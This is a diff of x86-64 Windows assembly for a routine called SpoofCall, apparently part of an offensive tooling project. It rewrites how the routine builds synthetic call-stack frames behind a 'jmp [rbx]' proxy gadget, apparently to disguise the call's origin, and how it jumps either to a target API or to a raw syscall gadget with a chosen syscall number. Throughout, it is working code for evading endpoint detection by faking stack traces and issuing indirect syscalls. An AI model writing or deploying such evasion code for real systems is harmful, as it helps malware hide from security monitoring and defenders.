@@ -84,54 +84,73 @@ SpoofCall:
     # Save the struct pointer to R11 immediately
     movq 0x38(%rbp), %r11
     
-    # Save non-volatile registers to struct
+    # 1. Save non-volatile registers to struct
     movq %rbx, 0x10(%r11)
     movq %rdi, 0x18(%r11)
-    movq %rsi, 0x58(%r11)
-    movq %r12, 0x60(%r11)
-    movq %r13, 0x68(%r11)
-    movq %r14, 0x70(%r11)
-    movq %r15, 0x78(%r11)
+    movq %rsi, 0x20(%r11)
+    movq %r12, 0x28(%r11)
+    movq %r13, 0x30(%r11)
+    movq %r14, 0x38(%r11)
+    movq %r15, 0x40(%r11)
     
-    # Save ssn, target, gadget to structured fields
+    # 2. Save control parameters to struct
     movq %rcx, 0x48(%r11)       # ssn
-    movq %rdx, 0x80(%r11)       # target API
-    movq %r8,  0x88(%r11)       # syscall gadget (0F 05)
+    movq %rdx, 0x50(%r11)       # target API
+    movq %r8,  0x58(%r11)       # syscall gadget (0F 05)
     
-    # Save original return address
+    # 3. Save original return address and fixup point
     movq 8(%rbp), %rax
-    movq %rax, 0x08(%r11)
-    
-    # Store restoration point in data.fixup
+    movq %rax, 0x08(%r11)       # original ret
     leaq .fixup(%rip), %rax
-    movq %rax, 0x00(%r11)
+    movq %rax, 0x00(%r11)       # fixup label
     
-    # 2. Pivot Stack and build Synthetic frames
+    # 4. Pivot Stack and build Synthetic frames
     andq $-16, %rsp
     
     # Push 0 to terminate stack walk
     pushq $0
     
-    # Frame 0: RtlUserThreadStart
-    subq 0x38(%r11), %rsp       # data.frame_0_size
-    movq 0x40(%r11), %rax       # data.frame_0_ret
+    # Loop to push synthetic frames from data.frames array
+    # R11 points to SpoofData. Frames start at 0x80.
+    # num_frames is at offset 0x70.
+    movq 0x70(%r11), %rcx       # rcx = num_frames
+    testq %rcx, %rcx
+    jz .sc_push_proxy
+    
+    # Start from the LAST frame in the array (RUTS) to push it first
+    # current_frame_ptr = 0x80 + (num_frames - 1) * 16
+    leaq 0x80(%r11), %r10       # r10 = frames[0]
+    movq %rcx, %rax
+    decq %rax
+    shlq $4, %rax               # rax = (num_frames - 1) * 16
+    addq %rax, %r10             # r10 = ptr to last FrameInfo
+
+.sc_frame_loop:
+    # FrameInfo is { ret: usize, size: usize }
+    movq 8(%r10), %rax          # rax = frame_size
+    subq %rax, %rsp             # allocate stack
+    movq 0(%r10), %rax          # rax = return_address
+    movq %rax, (%rsp)           # write return address
+    
+    subq $16, %r10              # move to previous frame in array
+    decq %rcx
+    jnz .sc_frame_loop
+
+.sc_push_proxy:
+    # Finally, push the Proxy Gadget Frame
+    subq 0x68(%r11), %rsp       # data.gadget_size
+    movq 0x60(%r11), %rax       # data.gadget_ret
     movq %rax, (%rsp)
     
-    # Frame 1: BaseThreadInitThunk
-    subq 0x20(%r11), %rsp       # data.frame_1_size
-    movq 0x28(%r11), %rax       # data.frame_1_ret
-    movq %rax, (%rsp)
-    
-    # Proxy Gadget Frame: JMP [RBX]
-    subq 0x30(%r11), %rsp       # data.gadget_size
-    movq 0x50(%r11), %rax       # data.gadget_ret (the 'jmp [rbx]' gadget)
-    movq %rax, (%rsp)
-    
-    # 3. Prepare for Execution
+    # 5. Prepare for Execution
     # Set RBX to the struct pointer (it will be used as jump target by gadget)
     movq %r11, %rbx
     
-    # Copy stack arguments (5+)
+    # Copy stack arguments (5+) to the TOP of the synthetic stack
+    # Windows x64 ABI: args 5+ start at RSP+0x28 (after 32 bytes shadow space + 8 bytes ret addr)
+    # But since we pushed multiple frames, they are already at the correct relative position
+    # IF the top frame (Proxy) allocated enough space.
+    
     movq %r9, %rcx              # arg_count
     cmpq $4, %rcx
     jle .sc_load_regs
@@ -141,7 +160,9 @@ SpoofCall:
     xorq %rax, %rax
 .sc_copy_loop:
     movq 32(%r10, %rax, 8), %r14 # source arg (index 4+)
-    movq %r14, 40(%rsp, %rax, 8) # target stack offset
+    # We must place these at the correct offset on the CURRENT stack
+    # which is [rsp + 0x28 + (i * 8)] for the callee
+    movq %r14, 40(%rsp, %rax, 8) 
     incq %rax
     loop .sc_copy_loop
 
@@ -154,37 +175,35 @@ SpoofCall:
     movq 24(%r10), %r9
     
     # Target API or Syscall?
-    movq 0x80(%rbx), %rax       # retrieved target API
+    # Using RBX instead of R11 because R11 is volatile and might be clobbered by jumps
+    movq 0x50(%rbx), %rax       # data.target_api
     testq %rax, %rax
     jnz .sc_do_jump
     
     # It's a syscall
-    movq 0x48(%rbx), %rax       # ssn
+    movq 0x48(%rbx), %rax       # data.ssn
     movq %rcx, %r10             # syscall uses r10
-    movq 0x88(%rbx), %r11       # syscall gadget (0F 05)
+    movq 0x58(%rbx), %r11       # data.syscall_gadget
     jmpq *%r11                  # Jump to syscall gadget
 
 .sc_do_jump:
     jmpq *%rax
 
 .fixup:
-    # 4. Restoration Point
-    # Upon return, the gadget "jmp [rbx]" brings us here.
-    # RBX still points to our SpoofData struct.
+    # 6. Restoration Point
     # RAX contains the status code from the target.
+    # RBX still points to our SpoofData struct.
     
     movq %rbx, %r11             # r11 = SpoofData*
-    
-    # Save the status code (RAX) temporarily in R10 (volatile)
-    movq %rax, %r10
+    movq %rax, %r10             # Save status code temporarily
     
     # Restore non-volatile registers
     movq 0x18(%r11), %rdi
-    movq 0x58(%r11), %rsi
-    movq 0x60(%r11), %r12
-    movq 0x68(%r11), %r13
-    movq 0x70(%r11), %r14
-    movq 0x78(%r11), %r15
+    movq 0x20(%r11), %rsi
+    movq 0x28(%r11), %r12
+    movq 0x30(%r11), %r13
+    movq 0x38(%r11), %r14
+    movq 0x40(%r11), %r15
     
     # Restore RBX last
     movq 0x10(%r11), %rbx
